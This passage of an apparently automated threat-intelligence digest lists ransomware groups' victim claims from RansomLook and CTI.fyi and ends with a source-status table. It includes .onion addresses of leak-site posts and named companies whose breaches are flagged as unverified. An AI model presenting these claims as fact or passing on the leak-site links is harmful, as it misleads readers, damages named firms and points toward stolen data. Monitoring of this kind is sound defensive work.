+Insurance Ransomware group claim; not independently verified. The observation/publication date is not the attack date.
+CVEs: Not stated in feed
+https://www.ransomlook.io//group/qilin
+
+Mekalerun By qilin
+RansomLook | Ransomware claim / observation | 2026-12-10T13:18:55+00:00
+Industrial Machinery & Equipment Ransomware group claim; not independently verified. The observation/publication date is not the attack date.
+CVEs: Not stated in feed
+https://www.ransomlook.io//group/qilin
+
+Intmed By rhysida
+RansomLook | Ransomware claim / observation | 2026-12-10T11:16:42+00:00
+Intmed Intmed is a Brazilian technology and innovation consultancy specializing in software engineering, product design, and business strategy. More Ransomware group claim; not independently verified. The observation/publication date is not the attack date.
+CVEs: Not stated in feed
+https://www.ransomlook.io//group/rhysida
+
+SG Consultants By vexy
+RansomLook | Ransomware claim / observation | 2026-12-10T10:15:54+00:00
+Multidisciplinary consultancy providing architecture, sustainable design, engineering-related consultancy, project management, development advisory and construction management services. The company serves clients across Singapore and Southeast Asia. Ransomware group claim; not independently verified. The observation/publication date is not the attack date.
+CVEs: Not stated in feed
+https://www.ransomlook.io//group/vexy
+
+Patrick O'Connor & Associates, L.P. (aurora)
+CTI.fyi | Ransomware claim / observation | 2026-12-10T14:05:30+00:00
+Threat Syndicate: aurora Claimed Victim: Patrick O'Connor & Associates, L.P. Date Discovered: 2026-12-10 14:05:30.439274 Post URL: http://u6lieui2dakbctcjea2bz4r4q32r7t36nwljovqbv7mxs6o2smgxixid.onion/blog/patrick-oconnor-associates-lp-e51a7a41 Ransomware group claim; not independently verified. The observation/publication date is not the attack date.
+CVEs: Not stated in feed
+https://cti.fyi/groups/aurora.html
+
+Global Aviation Training Services (ATS) Limited (aurora)
+CTI.fyi | Ransomware claim / observation | 2026-12-10T13:05:15+00:00
+Threat Syndicate: aurora Claimed Victim: Global Aviation Training Services (ATS) Limited Date Discovered: 2026-12-10 13:05:15.351578 Post URL: http://u6lieui2dakbctcjea2bz4r4q32r7t36nwljovqbv7mxs6o2smgxixid.onion/blog/global-aviation-training-services-ats-limited-6036e5a2 Ransomware group claim; not independently verified. The observation/publication date is not the attack date.
+CVEs: Not stated in feed
+https://cti.fyi/groups/aurora.html
+
+Intmed (rhysida)
+CTI.fyi | Ransomware claim / observation | 2026-12-10T10:05:03+00:00
+Threat Syndicate: rhysida Claimed Victim: Intmed Date Discovered: 2026-12-10 10:05:03.430251 Post URL: http://rhysidafohrhyy2aszi7bm32tnjat5xri65fopcxkdfxhi4tidsg7cad.onion/#intmed Ransomware group claim; not independently verified. The observation/publication date is not the attack date.
+CVEs: Not stated in feed
+https://cti.fyi/groups/rhysida.html
+
+Company #357 (N0n)
+CTI.fyi | Ransomware claim / observation | 2026-12-10T09:06:59+00:00
+Threat Syndicate: N0n Claimed Victim: Company #357 Date Discovered: 2026-12-10 09:06:59.215943 Post URL: http://nongzecboljwv3yfndkggsybsglfrkffw7bvk2zemuteoxe6etpusnad.onion/#company-357 Ransomware group claim; not independently verified. The observation/publication date is not the attack date.
+CVEs: Not stated in feed
+https://cti.fyi/groups/N0n.html
+
+Company #358 (N0n)
+CTI.fyi | Ransomware claim / observation | 2026-12-10T09:06:59+00:00
+Threat Syndicate: N0n Claimed Victim: Company #358 Date Discovered: 2026-12-10 09:06:59.215943 Post URL: http://nongzecboljwv3yfndkggsybsglfrkffw7bvk2zemuteoxe6etpusnad.onion/#company-358 Ransomware group claim; not independently verified. The observation/publication date is not the attack date.
+CVEs: Not stated in feed
+https://cti.fyi/groups/N0n.html
+
+SOURCE COVERAGE
+CISA KEV: OK; recent=6; shown=5; undated excluded=0
+MalwareBazaar: NOT CONFIGURED: MALWAREBAZAAR_AUTH_KEY required; recent=0; shown=0; undated excluded=0
+SANS Internet Storm Center: OK; recent=3; shown=3; undated excluded=0
+Cisco Talos: OK; recent=1; shown=1; undated excluded=0
+Microsoft Security: OK; recent=0; shown=0; undated excluded=0
+Google Threat Intelligence: OK; recent=0; shown=0; undated excluded=0
+Unit 42: OK; recent=2; shown=2; undated excluded=0
+Securelist: OK; recent=1; shown=1; undated excluded=0
+ESET WeLiveSecurity: OK; recent=0; shown=0; undated excluded=0
+Sophos: FAILED: TimeoutError; recent=0; shown=0; undated excluded=0
+BleepingComputer: OK; recent=12; shown=5; undated excluded=0
+SecurityWeek: OK; recent=10; shown=5; undated excluded=0
+RansomLook: OK; recent=25; shown=5; undated excluded=0
+CTI.fyi: OK; recent=21; shown=5; undated excluded=0
